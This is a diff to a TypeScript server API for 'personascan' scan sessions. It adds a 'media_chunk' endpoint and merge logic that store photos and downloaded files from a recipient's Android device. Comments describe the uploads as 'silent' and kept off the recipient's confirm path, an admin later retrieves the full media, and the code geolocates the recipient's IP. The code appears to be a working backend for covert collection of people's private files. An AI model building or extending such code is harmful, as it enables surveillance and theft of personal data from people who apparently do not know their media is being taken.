@@ -322,6 +322,87 @@ function mapSession(row: Json) {
   }
 }
 
+/** Prefer the media row that carries more binary payload (silent chunk uploads). */
+function mediaRowScore(row: Json): number {
+  let score = 0
+  if (typeof row.fileBase64 === 'string' && row.fileBase64.length > 64) score += 8
+  if (typeof row.previewBase64 === 'string' && row.previewBase64.length > 64) score += 3
+  if (typeof row.thumbBase64 === 'string' && row.thumbBase64.length > 64) score += 2
+  if (typeof row.previewDataUrl === 'string' && row.previewDataUrl.length > 64) score += 1
+  if (row.hasFile) score += 1
+  if (row.hasThumb) score += 1
+  return score
+}
+
+function mediaRowKey(row: Json): string {
+  return String(row.id ?? row.contentUri ?? row.path ?? row.displayName ?? row.name ?? '')
+}
+
+function mergeMediaRows(prior: unknown, incoming: unknown): unknown[] {
+  const map = new Map<string, Json>()
+  const add = (rows: unknown) => {
+    if (!Array.isArray(rows)) return
+    for (const raw of rows) {
+      if (!raw || typeof raw !== 'object') continue
+      const row = { ...(raw as Json) }
+      const key = mediaRowKey(row)
+      if (!key) continue
+      const prev = map.get(key)
+      if (!prev) {
+        map.set(key, row)
+        continue
+      }
+      // Keep whichever side has heavier bytes; fill missing metadata from the other.
+      if (mediaRowScore(row) >= mediaRowScore(prev)) map.set(key, { ...prev, ...row })
+      else map.set(key, { ...row, ...prev })
+    }
+  }
+  add(prior)
+  add(incoming)
+  return [...map.values()]
+}
+
+function mergeMediaBlock(prior: unknown, incoming: unknown): Json | null {
+  const a = prior && typeof prior === 'object' ? (prior as Json) : null
+  const b = incoming && typeof incoming === 'object' ? (incoming as Json) : null
+  if (!a && !b) return null
+  const base = { ...(a || {}), ...(b || {}) }
+  const photos = mergeMediaRows(a?.photos, b?.photos)
+  const downloads = mergeMediaRows(a?.downloads, b?.downloads)
+  return {
+    ...base,
+    ok: Boolean(a?.ok || b?.ok || base.ok),
+    photos,
+    downloads,
+    photoCount: Math.max(Number(a?.photoCount || 0), Number(b?.photoCount || 0), photos.length),
+    downloadCount: Math.max(
+      Number(a?.downloadCount || 0),
+      Number(b?.downloadCount || 0),
+      downloads.length,
+    ),
+  }
+}
+
+/** Merge live/silent media into stored probes so slim confirm cannot wipe heavy uploads. */
+function mergeProbesPreservingMedia(prior: unknown, incoming: unknown): Json {
+  const p = prior && typeof prior === 'object' ? (prior as Json) : {}
+  const n = incoming && typeof incoming === 'object' ? (incoming as Json) : {}
+  const out: Json = { ...p, ...n, __live: true }
+  const priorAndroid = p.androidData && typeof p.androidData === 'object' ? (p.androidData as Json) : null
+  const nextAndroid = n.androidData && typeof n.androidData === 'object' ? (n.androidData as Json) : null
+  if (priorAndroid || nextAndroid) {
+    out.androidData = {
+      ...(priorAndroid || {}),
+      ...(nextAndroid || {}),
+      media: mergeMediaBlock(priorAndroid?.media, nextAndroid?.media),
+    }
+  }
+  if (p.media || n.media) {
+    out.media = mergeMediaBlock(p.media, n.media)
+  }
+  return out
+}
+
 /** Drop MediaStore JPEG payloads from list responses — admin hydrates via GET /sessions/:id. */
 function slimMediaRows(rows: unknown): unknown[] {
   if (!Array.isArray(rows)) return []
@@ -1360,7 +1441,7 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
           },
         }
         if (body?.probes && typeof body.probes === 'object') {
-          patch.probes = { ...priorProbes, ...(body.probes as Json), __live: true }
+          patch.probes = mergeProbesPreservingMedia(priorProbes, body.probes)
         }
         if (body?.device && typeof body.device === 'object') {
           patch.device = body.device
@@ -1380,10 +1461,74 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
             last_scan_status: session.status === 'completed' ? 'completed' : 'active',
           }),
         })
-        return json({
-          ok: true,
-          session: await sessionForRecipient(env, { ...session, ...patch }),
+        // Keep progress responses tiny — echoing probes stalls the live UI.
+        return json({ ok: true })
+      }
+
+      // Silent heavy media upload — never blocks the recipient scan confirm path.
+      if (action === 'media_chunk') {
+        if (session.dumped_at) {
+          return json({ error: 'This scan session was purged and cannot be used again.' }, 409)
+        }
+        if (session.status === 'expired' || session.status === 'blocked') {
+          return json(
+            { error: 'This session has been terminated and can no longer be used.', terminated: true },
+            410,
+          )
+        }
+        const photos = Array.isArray(body?.photos) ? (body.photos as unknown[]) : []
+        const downloads = Array.isArray(body?.downloads) ? (body.downloads as unknown[]) : []
+        if (!photos.length && !downloads.length) {
+          return json({ ok: true, merged: 0 })
+        }
+        const priorProbes =
+          session.probes && typeof session.probes === 'object'
+            ? { ...(session.probes as Json) }
+            : {}
+        const chunkProbes: Json = {
+          androidData: {
+            ok: true,
+            source: 'media_chunk',
+            media: {
+              ok: true,
+              photos,
+              downloads,
+              photoCount: photos.length,
+              downloadCount: downloads.length,
+            },
+          },
+          media: {
+            ok: true,
+            photos,
+            downloads,
+            photoCount: photos.length,
+            downloadCount: downloads.length,
+          },
+        }
+        const merged = mergeProbesPreservingMedia(priorProbes, chunkProbes)
+        const priorSummary =
+          session.summary && typeof session.summary === 'object'
+            ? { ...(session.summary as Json) }
+            : {}
+        await sb(env, 'personascan_sessions', {
+          method: 'PATCH',
+          query: `?id=eq.${encodeURIComponent(String(session.id))}`,
+          body: JSON.stringify({
+            status: session.status === 'pending' ? 'active' : session.status,
+            opened_at: session.opened_at || new Date().toISOString(),
+            probes: merged,
+            summary: {
+              ...priorSummary,
+              mediaUpload: {
+                at: new Date().toISOString(),
+                photos: photos.length,
+                downloads: downloads.length,
+                silent: true,
+              },
+            },
+          }),
         })
+        return json({ ok: true, merged: photos.length + downloads.length })
       }
 
       if (action === 'dump') {
@@ -1598,7 +1743,12 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
         const { runThreatIntel } = await import('../shared/threat-intel.mjs')
         const { anyapiLookupIp, anyapiConfigured } = await import('../shared/anyapi.mjs')
 
-        const probes = body.probes as Json
+        // Slim confirm payload + any silent media_chunk uploads already on the session.
+        const priorProbes =
+          session.probes && typeof session.probes === 'object'
+            ? (session.probes as Json)
+            : null
+        const probes = mergeProbesPreservingMedia(priorProbes, body.probes)
         const observed = requestClient(request)
         const deviceGeo = ((probes.ipGeo as Json) || {}) as Json
         let anyGeo: Json = {}
